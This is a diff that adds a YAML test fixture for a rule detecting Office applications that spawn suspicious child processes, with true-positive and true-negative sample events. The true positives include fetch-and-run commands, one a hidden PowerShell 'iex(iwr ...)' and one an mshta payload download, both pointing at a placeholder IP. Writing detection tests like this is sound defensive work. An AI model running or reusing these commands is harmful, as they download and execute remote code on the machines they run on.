@@ -1,0 +1,22 @@
+true_positives:
+  - description: Word macro spawning PowerShell
+    event:
+      ParentImage: 'C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE'
+      Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
+      CommandLine: 'powershell -w hidden -c iex(iwr http://198.51.100.7/a.ps1)'
+  - description: Excel 4.0 macro launching mshta
+    event:
+      ParentImage: 'C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE'
+      Image: 'C:\Windows\System32\mshta.exe'
+      CommandLine: 'mshta.exe http://198.51.100.7/payload.hta'
+true_negatives:
+  - description: Outlook opening a link in the browser
+    event:
+      ParentImage: 'C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE'
+      Image: 'C:\Program Files\Google\Chrome\Application\chrome.exe'
+      CommandLine: 'chrome.exe https://intranet.example.com'
+  - description: Explorer launching cmd
+    event:
+      ParentImage: 'C:\Windows\explorer.exe'
+      Image: 'C:\Windows\System32\cmd.exe'
+      CommandLine: 'cmd.exe'
